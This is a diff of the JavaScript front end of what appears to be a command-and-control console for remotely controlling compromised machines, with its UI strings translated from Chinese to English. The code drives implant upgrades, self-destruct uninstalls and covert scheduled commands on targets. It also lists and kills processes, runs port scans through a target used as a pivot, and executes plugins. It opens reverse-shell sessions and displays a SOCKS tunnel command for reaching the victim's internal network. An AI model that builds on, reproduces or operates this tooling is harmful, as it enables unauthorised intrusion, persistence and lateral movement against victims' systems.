+  // Step 3: upgrade — wait for the agent echo; do not report success early
+  _upgStatus("⏳ Step 3/3: sending the upgrade command…", "var(--text-2)");
   const r3 = await fetch("/api/command", {
     method: "POST",
     headers: { "Content-Type": "application/json" },
     body: JSON.stringify({ agent_id: agentId, command: `upgrade ${savePath}` })
   });
   const d3 = await r3.json();
-  if (!r3.ok || d3.error) { _upgStatus("upgrade 命令失败: " + (d3.error || r3.status), "#e74c3c"); return; }
-  const upgOut = await _upgPollResponse(agentId, d3.command_id, 90, "步骤 3/3：等待 agent 确认升级");
+  if (!r3.ok || d3.error) { _upgStatus("upgrade command failed: " + (d3.error || r3.status), "#e74c3c"); return; }
+  const upgOut = await _upgPollResponse(agentId, d3.command_id, 90, "Step 3/3: waiting for the agent to confirm the upgrade");
   if (!upgOut) {
-    _upgStatus("❌ 升级无回显（超时）。不要假定已成功，请看终端。", "#e74c3c"); return;
+    _upgStatus("❌ No echo from the upgrade (timed out). Do not assume it worked — check the terminal.", "#e74c3c"); return;
   }
   if (/error|fail|invalid|not found/i.test(upgOut)) {
-    _upgStatus("❌ 升级失败：" + upgOut.substring(0, 200), "#e74c3c"); return;
+    _upgStatus("❌ Upgrade failed: " + upgOut.substring(0, 200), "#e74c3c"); return;
   }
-  _upgStatus("✅ Agent 已确认升级：" + upgOut.substring(0, 120), "#2ecc71");
-  toast("Upgrade 已得到 agent 确认", "success");
+  _upgStatus("✅ Agent confirmed the upgrade: " + upgOut.substring(0, 120), "#2ecc71");
+  toast("The agent confirmed the upgrade", "success");
 }
 
 // Poll messages for a specific command_id response, timeout in seconds
 async function _upgPollResponse(agentId, cmdId, timeoutSecs, label) {
   const deadline = Date.now() + timeoutSecs * 1000;
-  const title = label || "步骤 1/3：等待 agent 下载文件";
+  const title = label || "Step 1/3: waiting for the agent to download the file";
   while (Date.now() < deadline) {
     await new Promise(res => setTimeout(res, 3000));
     try {
@@ -4130,9 +4131,9 @@ async function _upgPollResponse(agentId, cmdId, timeoutSecs, label) {
 }
 
 async function upgSendManual() {
-  if (!S.selectedAgent) { toast("先选择 agent", "error"); return; }
+  if (!S.selectedAgent) { toast("Select an agent first", "error"); return; }
   const path = (document.getElementById("upg-manual-path")?.value || "").trim();
-  if (!path) { toast("请输入远程文件路径", "error"); return; }
+  if (!path) { toast("Enter the remote file path", "error"); return; }
 
   // Persist silently
   fetch("/api/settings", {
@@ -4147,26 +4148,26 @@ async function upgSendManual() {
     body: JSON.stringify({ agent_id: S.selectedAgent.id, command: `upgrade ${path}` })
   });
   const d = await r.json();
-  if (!r.ok || d.error) { toast("发送失败: " + (d.error || r.status), "error"); return; }
-  _upgStatus("⏳ 等待 agent 确认手动升级…", "var(--text-2)");
-  const out = await _upgPollResponse(S.selectedAgent.id, d.command_id, 90, "手动升级：等待确认");
+  if (!r.ok || d.error) { toast("Failed to send: " + (d.error || r.status), "error"); return; }
+  _upgStatus("⏳ Waiting for the agent to confirm the manual upgrade…", "var(--text-2)");
+  const out = await _upgPollResponse(S.selectedAgent.id, d.command_id, 90, "Manual upgrade: waiting for confirmation");
   if (!out) {
-    toast("升级无回显（超时），不要假定已成功", "error");
-    _upgStatus("❌ 手动升级无回显", "#e74c3c");
+    toast("No echo from the upgrade (timed out); do not assume it worked", "error");
+    _upgStatus("❌ No echo from the manual upgrade", "#e74c3c");
     return;
   }
   if (/error|fail|invalid|not found/i.test(out)) {
-    toast("升级失败: " + out.substring(0, 160), "error");
+    toast("Upgrade failed: " + out.substring(0, 160), "error");
     _upgStatus("❌ " + out.substring(0, 160), "#e74c3c");
     return;
   }
-  toast("Agent 已确认升级", "success");
+  toast("Agent confirmed the upgrade", "success");
   _upgStatus("✅ " + out.substring(0, 120), "#2ecc71");
 }
 
 async function upgUninstall() {
-  if (!S.selectedAgent) { toast("先选择 agent", "error"); return; }
-  if (!confirm(`确认卸载 agent ${S.selectedAgent.hostname}（${S.selectedAgent.id}）？\n\n此操作不可逆，agent 将自毁并从目标机器彻底删除。`)) return;
+  if (!S.selectedAgent) { toast("Select an agent first", "error"); return; }
+  if (!confirm(`Uninstall agent ${S.selectedAgent.hostname} (${S.selectedAgent.id})?\n\nThis cannot be reversed: the agent self-destructs and is removed from the target entirely.`)) return;
 
   const r = await fetch("/api/command", {
     method: "POST",
@@ -4174,8 +4175,8 @@ async function upgUninstall() {
     body: JSON.stringify({ agent_id: S.selectedAgent.id, command: "uninstall" })
   });
   const d = await r.json();
-  if (!r.ok || d.error) { toast("发送失败: " + (d.error || r.status), "error"); return; }
-  toast("Uninstall 命令已发送，agent 将自毁", "success");
+  if (!r.ok || d.error) { toast("Failed to send: " + (d.error || r.status), "error"); return; }
+  toast("Uninstall command sent; the agent will self-destruct", "success");
 }
 
 // ── Agent-internal schedule (no crontab on the target) ───────────────────────
@@ -4210,7 +4211,7 @@ function _scheduleIntervalSecs() {
 }
 
 async function _scheduleSend(cmd) {
-  if (!S.selectedAgent) { toast("请先选择 agent", "error"); return false; }
+  if (!S.selectedAgent) { toast("Select an agent first", "error"); return false; }
   const r = await fetch("/api/command", {
     method: "POST",
     headers: { "Content-Type": "application/json" },
@@ -4218,10 +4219,10 @@ async function _scheduleSend(cmd) {
   });
   const d = await r.json().catch(() => ({}));
   if (!r.ok || d.error) {
-    toast("发送失败: " + (d.error || r.status), "error");
+    toast("Failed to send: " + (d.error || r.status), "error");
     return false;
   }
-  toast("已发送，等 Agent 回显（通常一个轮询周期）", "info");
+  toast("Sent; waiting for the Agent echo (usually one polling cycle)", "info");
   return true;
 }
 
@@ -4229,12 +4230,12 @@ async function scheduleAdd() {
   const secs = _scheduleIntervalSecs();
   const cmd = (document.getElementById("sch-cmd")?.value || "").trim();
   if (secs < 10 || secs > 604800) {
-    toast("间隔须 10 秒～7 天", "error");
+    toast("The interval must be between 10 seconds and 7 days", "error");
     return;
   }
-  if (!cmd) { toast("填写要周期执行的命令", "error"); return; }
+  if (!cmd) { toast("Enter the command to run on a schedule", "error"); return; }
   if (/^schedule(\s|$)/i.test(cmd)) {
-    toast("不要把 schedule 自己再套一层", "error");
+    toast("Do not wrap schedule around itself", "error");
     return;
   }
   await _scheduleSend(`schedule add ${secs} ${cmd}`);
@@ -4243,7 +4244,7 @@ async function scheduleAdd() {
 async function scheduleRefresh() {
   const el = document.getElementById("sch-result");
   if (el && !S.selectedAgent) {
-    el.textContent = "先在左侧选一台 Agent。";
+    el.textContent = "Select an Agent on the left first.";
     return;
   }
   await _scheduleSend("schedule ls");
@@ -4252,14 +4253,14 @@ async function scheduleRefresh() {
 async function scheduleRm() {
   const id = parseInt(document.getElementById("sch-rm-id")?.value, 10);
   if (!Number.isFinite(id) || id < 1) {
-    toast("先填要删除的任务 #id", "error");
+    toast("Enter the task #id to delete first", "error");
     return;
   }
   await _scheduleSend(`schedule rm ${id}`);
 }
 
 async function scheduleClear() {
-  if (!confirm("清空这台 Agent 上全部内置定时任务？")) return;
+  if (!confirm("Clear every built-in scheduled task on this Agent?")) return;
   await _scheduleSend("schedule clear");
 }
 
@@ -4270,7 +4271,7 @@ async function downloadConsoleBackup() {
     const r = await fetch("/api/backup");
     if (!r.ok) {
       const d = await r.json().catch(() => ({}));
-      toast(d.error || "备份失败", "error");
+      toast(d.error || "Backup failed", "error");
       return;
     }
     const blob = await r.blob();
@@ -4285,19 +4286,19 @@ async function downloadConsoleBackup() {
     a.click();
     a.remove();
     URL.revokeObjectURL(url);
-    toast("备份已开始下载（含密钥，请妥善保存）", "success");
+    toast("Backup download started (it contains keys — store it safely)", "success");
   } catch (e) {
-    toast("备份失败: " + e, "error");
+    toast("Backup failed: " + e, "error");
   } finally {
     if (btn) btn.disabled = false;
   }
 }
 
 
-/* ═════════ FORANG 功能面板：进程 / 网络探测 / 插件 / 链路图 ═════════ */
+/* ═════════ FORANG feature panels: processes / network / plugins / attack graph ═════════ */
 
 function _agentOrToast() {
-  if (!S.selectedAgent) { toast("先在左侧选择 Agent", "error"); return null; }
+  if (!S.selectedAgent) { toast("Select an Agent on the left first", "error"); return null; }
   return S.selectedAgent.id;
 }
 
@@ -4308,15 +4309,15 @@ async function _capi(path, opts) {
   return d;
 }
 
-// ── 进程 ──
+// ── Processes ──
 async function procRefresh() {
   const aid = _agentOrToast(); if (!aid) return;
   const tbody = document.getElementById("proc-tbody");
-  tbody.innerHTML = '<tr><td colspan="4" style="padding:16px;text-align:center;opacity:.55">命令已下发，等待 Beacon 回传（约 3~10 秒）…</td></tr>';
+  tbody.innerHTML = '<tr><td colspan="4" style="padding:16px;text-align:center;opacity:.55">Command issued; waiting for the Beacon to report back (about 3–10s)…</td></tr>';
   const d = await _capi(`/api/proc?agent_id=${encodeURIComponent(aid)}`);
   if (!d) return;
   if (!d.procs?.length) {
-    tbody.innerHTML = '<tr><td colspan="4" style="padding:16px;text-align:center;opacity:.55">无进程数据</td></tr>';
+    tbody.innerHTML = '<tr><td colspan="4" style="padding:16px;text-align:center;opacity:.55">No process data</td></tr>';
     return;
   }
   tbody.innerHTML = d.procs.map(p => `
@@ -4330,7 +4331,7 @@ async function procRefresh() {
 
 async function procKill(pid) {
   const aid = _agentOrToast(); if (!aid) return;
-  if (!confirm(`Kill 进程 ${pid}？`)) return;
+  if (!confirm(`Kill process ${pid}?`)) return;
   const d = await _capi("/api/proc/kill", {
     method: "POST", headers: { "Content-Type": "application/json" },
     body: JSON.stringify({ agent_id: aid, pid }),
@@ -4338,48 +4339,48 @@ async function procKill(pid) {
   if (d) { toast(d.output || "done", "info"); setTimeout(procRefresh, 1500); }
 }
 
-// ── 网络探测 ──
+// ── Network probe ──
 async function netScan() {
   const aid = _agentOrToast(); if (!aid) return;
   const host = document.getElementById("net-host").value.trim() || "127.0.0.1";
   const ports = document.getElementById("net-ports").value.split(",").map(x => parseInt(x.trim())).filter(n => n > 0 && n < 65536);
-  if (!ports.length) { toast("端口列表为空", "error"); return; }
+  if (!ports.length) { toast("The port list is empty", "error"); return; }
   const out = document.getElementById("net-out");
-  out.textContent = `[*] 扫描 ${host}（${ports.length} 端口，目标机为跳板）…`;
+  out.textContent = `[*] Scanning ${host} (${ports.length} ports, using the target as a pivot)…`;
   const d = await _capi("/api/net/scan", {
     method: "POST", headers: { "Content-Type": "application/json" },
     body: JSON.stringify({ agent_id: aid, host, ports }),
   });
-  out.textContent = d ? (d.output || "（无输出）") : "[!] 扫描失败";
+  out.textContent = d ? (d.output || "(no output)") : "[!] Scan failed";
 }
 
 async function netNetstat() {
   const aid = _agentOrToast(); if (!aid) return;
   const out = document.getElementById("net-out");
-  out.textContent = "[*] 获取中…";
+  out.textContent = "[*] Fetching…";
   const d = await _capi("/api/net/netstat", {
     method: "POST", headers: { "Content-Type": "application/json" },
     body: JSON.stringify({ agent_id: aid }),
   });
-  out.textContent = d ? (d.output || "（无输出）") : "[!] 失败";
+  out.textContent = d ? (d.output || "(no output)") : "[!] Failed";
 }
 
-// ── 插件 ──
+// ── Plugins ──
 async function pluginsRefresh() {
   const list = document.getElementById("plugin-list");
   const d = await _capi("/api/plugins");
   if (!d) return;
   if (!d.plugins?.length) {
-    list.innerHTML = '<div style="opacity:.55;padding:12px">无插件</div>';
+    list.innerHTML = '<div style="opacity:.55;padding:12px">No plugins</div>';
     return;
   }
   list.innerHTML = d.plugins.map(pl => `
     <div style="display:flex;align-items:center;gap:12px;padding:10px 14px;background:var(--bg-2);border:1px solid var(--border);border-radius:6px">
       <div style="flex:1;min-width:0">
-        <div style="font-weight:600">${esc(pl.name)} ${pl.builtin ? '<span class="agent-chip">内置</span>' : ""}</div>
+        <div style="font-weight:600">${esc(pl.name)} ${pl.builtin ? '<span class="agent-chip">built-in</span>' : ""}</div>
         <div style="font-size:11px;opacity:.65">${esc(pl.description || "")}</div>
       </div>
-      <button class="btn-primary" style="padding:5px 14px" onclick="pluginRun(${pl.id}, '${esc(pl.name)}')">▶ 执行</button>
+      <button class="btn-primary" style="padding:5px 14px" onclick="pluginRun(${pl.id}, '${esc(pl.name)}')">▶ Run</button>
     </div>`).join("");
 }
 
@@ -4387,29 +4388,29 @@ async function pluginRun(id, name) {
   const aid = _agentOrToast(); if (!aid) return;
   const out = document.getElementById("plugin-out");
   out.style.display = "block";
-  out.textContent = `[*] 插件「${name}」执行中…`;
+  out.textContent = `[*] Running plugin "${name}"…`;
   const d = await _capi("/api/plugins/run", {
     method: "POST", headers: { "Content-Type": "application/json" },
     body: JSON.stringify({ agent_id: aid, plugin_id: id }),
   });
   if (!d) return;
   const ok = (d.steps || []).filter(s => !s.error).length;
-  out.textContent = `「${d.plugin}」 ${ok}/${(d.steps || []).length} 条成功\n\n` +
+  out.textContent = `"${d.plugin}" ${ok}/${(d.steps || []).length} steps succeeded\n\n` +
     (d.steps || []).map(s => `$ ${s.cmd}  (${s.ms}ms)\n${s.error ? "[!] " + s.error : (s.output || "").slice(0, 3000)}\n`).join("\n");
 }
 
-// ── 链路图 ──
+// ── Attack graph ──
 async function graphRefresh() {
   const aid = _agentOrToast(); if (!aid) return;
   const list = document.getElementById("graph-list");
   const d = await _capi(`/api/graph?agent_id=${encodeURIComponent(aid)}`);
   if (!d) return;
   if (!d.nodes?.length) {
-    list.innerHTML = '<div style="opacity:.55;padding:12px">图暂空——执行命令/插件/采集后动作会自动入图</div>';
+    list.innerHTML = '<div style="opacity:.55;padding:12px">Graph is empty — commands, plugins and collection actions are added automatically</div>';
     return;
   }
   const typeColor = { beacon: "#8b949e", action: "#58a6ff", plugin: "#d2a8ff", collect: "#3fb950", schedule: "#d29922" };
-  const typeLabel = { beacon: "会话", action: "动作", plugin: "插件", collect: "采集", schedule: "定时" };
+  const typeLabel = { beacon: "session", action: "action", plugin: "plugin", collect: "collection", schedule: "schedule" };
   list.innerHTML = d.nodes.map(n => `
     <div style="display:flex;gap:12px;padding:10px 14px;background:var(--bg-2);border:1px solid var(--border);border-radius:6px">
       <span style="flex-shrink:0;font-size:10px;font-weight:700;color:#fff;background:${typeColor[n.type] || "#888"};border-radius:4px;padding:2px 8px;height:fit-content">${esc(typeLabel[n.type] || n.type)}</span>
@@ -4422,10 +4423,10 @@ async function graphRefresh() {
 }
 
 
-/* ═══ 安全：DOM 级 HTML 净化（审计修复）
- * marked.parse 不净化 HTML——报告内容由 beacon 回显/审计明细汇聚（目标机可控），
- * 未净化直接 innerHTML = 目标机 → 操作员浏览器存储型 XSS（窃取 localStorage token）。
- * 规则：移除危险标签整体、on* 事件属性、javascript:/vbscript:/非图片 data: URL。 */
+/* ═══ Security: DOM-level HTML sanitisation (audit fix)
+ * marked.parse does not sanitise HTML — report content aggregates beacon echoes and audit details (target-controlled),
+ * and feeding it to innerHTML unsanitised is target → operator-browser stored XSS (stealing the localStorage token).
+ * Rules: drop dangerous elements wholesale, on* event attributes, and javascript:/vbscript:/non-image data: URLs. */
 function sanitizeHTML(html) {
   const tpl = document.createElement("template");
   tpl.innerHTML = String(html || "");
@@ -4450,14 +4451,14 @@ function sanitizeHTML(html) {
   return tpl.innerHTML;
 }
 
-/* ═════════ 二期移植：反弹Shell（goc2 PTY xterm）/ 隧道 / 报告 ═════════ */
+/* ═════════ Second-stage port: reverse shell (goc2 PTY xterm) / tunnel / report ═════════ */
 
 const PTY = { term: null, fit: null, sid: null, agent: null, cursor: 0, timer: null, alive: false };
 
 async function ptyConnect() {
-  if (!S.selectedAgent) { toast("先选择 Agent", "error"); return; }
-  if (PTY.term) { toast("已连接", "info"); return; }
-  // 动态加载 xterm（vendor 已内嵌）
+  if (!S.selectedAgent) { toast("Select an Agent first", "error"); return; }
+  if (PTY.term) { toast("Connected", "info"); return; }
+  // Load xterm dynamically (vendored already)
   if (!window.Terminal) {
     await new Promise((res, rej) => {
       const l = document.createElement("link"); l.rel = "stylesheet";
@@ -4465,7 +4466,7 @@ async function ptyConnect() {
       const s = document.createElement("script");
       s.src = "static/vendor/xterm/xterm.js"; s.onload = res; s.onerror = rej;
       document.head.appendChild(s);
-    }).catch(() => { toast("xterm 加载失败", "error"); return; });
+    }).catch(() => { toast("Failed to load xterm", "error"); return; });
   }
   const term = new Terminal({ fontSize: 12, theme: { background: "#0d1117" }, cursorBlink: true });
   const mount = document.getElementById("pty-term");
@@ -4477,21 +4478,21 @@ async function ptyConnect() {
     method: "POST", headers: { "Content-Type": "application/json" },
     body: JSON.stringify({ agent_id: PTY.agent, cols: Math.floor(mount.clientWidth / 8.4), rows: Math.floor(mount.clientHeight / 17) }),
   });
-  if (!d || !d.session_id) { ptyCleanup(); toast("PTY attach 失败", "error"); return; }
+  if (!d || !d.session_id) { ptyCleanup(); toast("PTY attach failed", "error"); return; }
   PTY.sid = d.session_id;
   document.getElementById("wsshell-status").textContent = d.spawn_to || "connected";
   document.getElementById("wsshell-status").className = "agent-chip chip-online";
-  toast("Shell 已连接（" + (d.spawn_to || "") + "）", "success");
+  toast("Shell connected (" + (d.spawn_to || "") + "）", "success");
 
-  // attach 是异步任务（beacon 需 1-2 心跳处理）——等首个输出到达再启用输入，
-  // 否则先打的字会被丢进未就绪的会话
+  // attach is asynchronous (the beacon needs 1-2 heartbeats) — enable input only once the first output arrives,
+  // otherwise anything typed early lands in a session that is not ready
   PTY.ready = false;
   const _origPoll = ptyPoll;
   ptyPoll = async function() {
     await _origPoll();
     if (!PTY.ready && PTY.term && PTY.term.buffer.active.length > 1) {
       PTY.ready = true;
-      PTY.term.write("\r\n[会话就绪，可输入命令]\r\n");
+      PTY.term.write("\r\n[session ready, commands accepted]\r\n");
     }
   };
   term.onData(data => {
@@ -4518,7 +4519,7 @@ async function ptyPoll() {
   }
   PTY.cursor = d.cursor || PTY.cursor;
   if (d.alive === false) {
-    PTY.term.write("\r\n[会话已结束]\r\n");
+    PTY.term.write("\r\n[session ended]\r\n");
     ptyDisconnect(true);
   }
 }
@@ -4531,40 +4532,40 @@ async function ptyDisconnect(silent) {
     });
   }
   ptyCleanup();
-  if (!silent) toast("Shell 已断开", "info");
+  if (!silent) toast("Shell disconnected", "info");
 }
 
 function ptyCleanup() {
   if (PTY.timer) clearInterval(PTY.timer);
   PTY.timer = null; PTY.sid = null; PTY.term = null; PTY.cursor = 0;
   const st = document.getElementById("wsshell-status");
-  if (st) { st.textContent = "未连接"; st.className = "agent-chip chip-offline"; }
+  if (st) { st.textContent = "Disconnected"; st.className = "agent-chip chip-offline"; }
 }
 
-// ── 隧道（goc2 socks + forwarders）──
+// ── Tunnel (goc2 socks + forwarders) ──
 async function tunnelLoad() {
   const out = document.getElementById("tunnel-out");
   if (!out) return;
-  out.textContent = "[*] 加载中…";
+  out.textContent = "[*] Loading…";
   const d = await _capi("/api/tunnel/status");
   if (!d) return;
-  let md = "## SOCKS 隧道\n\n";
+  let md = "## SOCKS tunnel\n\n";
   const sk = d.socks || {};
-  md += sk.running ? `- 状态：**运行中** \`${sk.addr}\`\n- 活跃 Beacon：${sk.active_beacons}\n- 用法：\`curl --socks5-hostname <server>${sk.addr} 目标URL\`（经目标机内网出网）\n`
-                   : "- 状态：未启用（goc2 server 需 -socks 参数）\n";
-  md += "\n## Forwarders（VPS 流量转发节点）\n\n";
+  md += sk.running ? `- Status: **running** \`${sk.addr}\`\n- Active beacons: ${sk.active_beacons}\n- Usage: \`curl --socks5-hostname <server>${sk.addr} TARGET_URL\` (egresses through the target's internal network)\n`
+                   : "- Status: not enabled (the goc2 server needs the -socks flag)\n";
+  md += "\n## Forwarders (VPS traffic relay nodes)\n\n";
   const fw = d.forwarders || [];
-  if (!fw.length) md += "（暂无）\n";
+  if (!fw.length) md += "(none yet)\n";
   else {
-    md += "| 名称 | VPS | 状态 |\n|---|---|---|\n";
+    md += "| Name | VPS | Status |\n|---|---|---|\n";
     fw.forEach(f => md += `| ${f.name} | ${f.vps_host}:${f.vps_port} | ${f.status || "-"} |\n`);
   }
   out.textContent = md;
 }
 
-// ── 报告（markdown 渲染 + 下载）──
+// ── Report (markdown rendering + download) ──
 async function p2ReportLoad() {
-  if (!S.selectedAgent) { toast("先选择 Agent", "error"); return; }
+  if (!S.selectedAgent) { toast("Select an Agent first", "error"); return; }
   const el = document.getElementById("report-content");
   el.innerHTML = '<div style="color:var(--text-muted);padding:20px">Generating…</div>';
   const d = await _capi(`/api/report/${S.selectedAgent.id}`);
@@ -4572,7 +4573,7 @@ async function p2ReportLoad() {
   el.innerHTML = sanitizeHTML(window.marked ? marked.parse(d.report || "") : `<pre>${esc(d.report || "")}</pre>`);
 }
 
-// 覆盖原 report 下载（原实现走 Flask fmt=md）
+// Overrides the original report download (which went through Flask fmt=md)
 async function reportDownload() {
   if (!S.selectedAgent) return;
   const d = await _capi(`/api/report/${S.selectedAgent.id}`);
@@ -4585,9 +4586,9 @@ async function reportDownload() {
 }
 
 
-/* ═══ 报告面板接管：原版 loadReport/downloadReport 走 Flask 契约（/api/report JSON
- * 结构 + renderReport 解析），FORANG 适配层返回 {report: markdown}——同名覆盖，
- * 面板按钮/搜索/下载全部走 markdown 渲染。 */
+/* ═══ Report panel takeover: the original loadReport/downloadReport followed the Flask contract (/api/report JSON
+ * structure parsed by renderReport), while the FORANG adapter returns {report: markdown} — overridden by name,
+ * so the panel buttons, search and download all go through markdown rendering. */
 loadReport = p2ReportLoad;
 downloadReport = function(ev) { if (ev) ev.preventDefault(); reportDownload(); };
 reportSearch = function(q) {
